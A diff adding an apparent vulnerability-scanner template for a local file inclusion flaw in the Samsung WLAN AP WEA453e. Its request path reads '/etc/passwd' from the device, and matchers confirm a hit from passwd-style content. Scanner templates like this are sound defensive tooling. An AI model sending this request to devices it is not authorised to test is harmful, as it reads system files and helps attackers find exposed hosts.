@@ -1,0 +1,24 @@
+id: samsung-wlan-ap-lfi
+info:
+  name: Samsung WLAN AP WEA453e - Local File Inclusion
+  severity: high
+  tags:
+  - xss
+  - samsung
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/(download)/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+    - bin:.*:1:1
+  - type: status
+    status:
+    - 200
